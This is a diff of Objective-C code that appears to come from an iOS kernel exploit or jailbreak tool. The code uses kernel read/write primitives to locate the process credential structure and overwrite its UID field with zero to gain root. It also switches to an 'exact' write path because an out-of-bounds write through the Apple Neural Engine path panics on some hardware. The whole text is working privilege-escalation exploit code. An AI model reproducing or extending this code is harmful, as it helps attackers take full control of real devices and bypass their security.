@@ -1344,6 +1344,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             @"ZERO ucred+%#x = %#llx", off, word]];
     }
 
+    // End the KBULK session before writing: the non-composed exact write
+    // path uses its own ANE model loads and scratch setup.
+    krw_kread_bulk_session_end();
+
     uint32_t newUID = currentUID;
     unsigned attempts = 0;
     for (unsigned off = 0; off + 8 <= sizeof(window) && attempts < 4;
@@ -1354,15 +1358,23 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         if (low != currentUID) continue;
         uint64_t address = targetCredential + (uint64_t)off;
         [self append:[NSString stringWithFormat:
-            @"ZERO try=%u address=%#llx word=%#llx", attempts, address, word]];
-        int zeroStatus = krw_kzero64(address);
-        uint64_t backWord = 0;
-        krw_kreadbuf(address, &backWord, sizeof(backWord));
+            @"ZERO try=%u address=%#llx word=%#llx route=exact-noncomposed",
+            attempts, address, word]];
+        // Use exact write (non-composed path for heap targets) instead of
+        // krw_kzero64 which uses the ANE zero carrier OOB and panics for
+        // heap addresses on H18.
+        int zeroStatus = krw_kwrite64_exact(address, 0);
+        [self append:[NSString stringWithFormat:
+            @"ZERO exact status=%d", zeroStatus]];
+        if (zeroStatus != KRWStatusOK) {
+            [self append:[NSString stringWithFormat:
+                @"ZERO exact write failed: %@", krw_last_error()]];
+            break;
+        }
         newUID = (uint32_t)getuid();
         [self append:[NSString stringWithFormat:
-            @"ZERO status=%d back=%#llx uid=%u euid=%u gid=%u",
-            zeroStatus, backWord, newUID, (uint32_t)geteuid(),
-            (uint32_t)getgid()]];
+            @"ZERO uid=%u euid=%u gid=%u",
+            newUID, (uint32_t)geteuid(), (uint32_t)getgid()]];
         ++attempts;
         if (newUID == 0) break;
     }
@@ -1371,10 +1383,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"ZERO done attempts=%u root=%d", attempts, newUID == 0 ? 1 : 0]];
 
     if (newUID == 0) {
-        [self runCapabilityMatrix];
+        int bulkStatus = krw_kread_bulk_session_begin();
+        if (bulkStatus == KRWStatusOK) {
+            [self runCapabilityMatrix];
+            krw_kread_bulk_session_end();
+        }
     }
 
-    krw_kread_bulk_session_end();
     return newUID == 0 ? KRWStatusOK : KRWStatusVerificationFailed;
 }
 
